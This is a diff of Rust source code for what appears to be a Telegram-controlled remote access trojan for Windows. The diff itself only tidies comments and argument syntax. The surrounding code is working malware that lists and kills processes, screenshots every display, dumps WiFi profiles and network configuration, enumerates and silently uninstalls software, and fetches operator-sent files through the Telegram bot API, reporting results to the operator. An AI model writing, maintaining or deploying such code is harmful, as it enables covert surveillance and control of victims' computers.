@@ -1,5 +1,3 @@
-// BUGFIX #3: was missing imports AND missing 6 functions called from handler.rs:
-//   ps, killpid, screenshot, download, wifi, ipinfo, upload
 use std::process::Command;
 use std::fs;
 use std::path::Path;
@@ -9,13 +7,11 @@ use crate::config;
 
 pub fn ps(client: &Client) {
     let out = Command::new("cmd.exe")
-        .args(&["/C", "tasklist /FO TABLE /NH"])
+        .args(["/C", "tasklist /FO TABLE /NH"])
         .output();
     match out {
         Ok(o) => {
             let stdout = String::from_utf8_lossy(&o.stdout);
-            // BUGFIX #13: was &stdout[0..3500] — panics on UTF-8 boundary.
-            //   use chars().take() to slice safely.
             let truncated: String = stdout.chars().take(3500).collect();
             send_message(client, &format!("<b>Processes:</b>\n<pre>{}</pre>", escape_html(&truncated)));
         }
@@ -27,7 +23,7 @@ pub fn killpid(client: &Client, args: &str) {
     if args.is_empty() {
         return send_message(client, "<b>Error:</b> <pre>Usage: #kp &lt;pid&gt;</pre>");
     }
-    let out = Command::new("cmd.exe").args(&["/C", "taskkill", "/F", "/PID", args]).output();
+    let out = Command::new("cmd.exe").args(["/C", "taskkill", "/F", "/PID", args]).output();
     match out {
         Ok(o) => {
             let stdout = String::from_utf8_lossy(&o.stdout);
@@ -42,7 +38,6 @@ pub fn killpid(client: &Client, args: &str) {
 
 pub fn screenshot(client: &Client) {
     send_message(client, "<b>Screenshot</b>\n<pre>capturing...</pre>");
-    // screenshots crate grabs all displays; take first
     let monitors = screenshots::Screen::all().unwrap_or_default();
     for (i, monitor) in monitors.iter().enumerate() {
         let img = match monitor.capture() { Ok(i) => i, Err(_) => continue };
@@ -73,12 +68,12 @@ pub fn download(client: &Client, args: &str) {
 
 pub fn wifi(client: &Client) {
     let out = Command::new("cmd.exe")
-        .args(&["/C", "netsh wlan show profiles"])
+        .args(["/C", "netsh wlan show profiles"])
         .output();
     match out {
         Ok(o) => {
             let s = String::from_utf8_lossy(&o.stdout);
-            let truncated: String = s.chars().take(3500).collect();  // BUGFIX #13
+            let truncated: String = s.chars().take(3500).collect();
             send_message(client, &format!("<b>WiFi profiles:</b>\n<pre>{}</pre>", escape_html(&truncated)));
         }
         Err(e) => send_message(client, &format!("<b>Error:</b> <pre>{}</pre>", escape_html(&e.to_string()))),
@@ -87,7 +82,7 @@ pub fn wifi(client: &Client) {
 
 pub fn ipinfo(client: &Client) {
     let out = Command::new("cmd.exe")
-        .args(&["/C", "ipconfig /all"])
+        .args(["/C", "ipconfig /all"])
         .output();
     match out {
         Ok(o) => {
@@ -99,7 +94,6 @@ pub fn ipinfo(client: &Client) {
     }
 }
 
-// upload — operator sent a file to the bot, we download it via getFile API
 pub fn upload(client: &Client, file_id: &str, file_name: &str) {
     let url = format!("https://api.telegram.org/bot{}/getFile?file_id={}",
         config::bot_token(), file_id);
@@ -135,11 +129,11 @@ pub fn upload(client: &Client, file_id: &str, file_name: &str) {
 
 pub fn list_apps(client: &Client) {
     let ps_cmd = "Get-ItemProperty HKLM:\\Software\\Wow6432Node\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\* | Select-Object DisplayName, DisplayVersion, Publisher | Format-Table -AutoSize | Out-String -Width 4096";
-    let out = Command::new("powershell").args(&["-NoProfile", "-Command", ps_cmd]).output();
+    let out = Command::new("powershell").args(["-NoProfile", "-Command", ps_cmd]).output();
     match out {
         Ok(o) => {
             let stdout = String::from_utf8_lossy(&o.stdout);
-            let truncated: String = stdout.chars().take(3500).collect();   // BUGFIX #13
+            let truncated: String = stdout.chars().take(3500).collect();
             send_message(client, &format!("<b>Installed Apps:</b>\n<pre>{}</pre>", escape_html(&truncated)));
         }
         Err(e) => send_message(client, &format!("<b>Error:</b> <pre>{}</pre>", escape_html(&e.to_string()))),
@@ -151,7 +145,7 @@ pub fn uninstall_app(client: &Client, args: &str) {
         return send_message(client, "<b>Error:</b> <pre>Usage: #uninstall &lt;app_name&gt;</pre>");
     }
     let cmd = format!("winget uninstall --name \"{}\" --silent --accept-source-agreements", args);
-    let out = Command::new("cmd.exe").args(&["/C", &cmd]).output();
+    let out = Command::new("cmd.exe").args(["/C", &cmd]).output();
     match out {
         Ok(o) => {
             let stdout = String::from_utf8_lossy(&o.stdout);
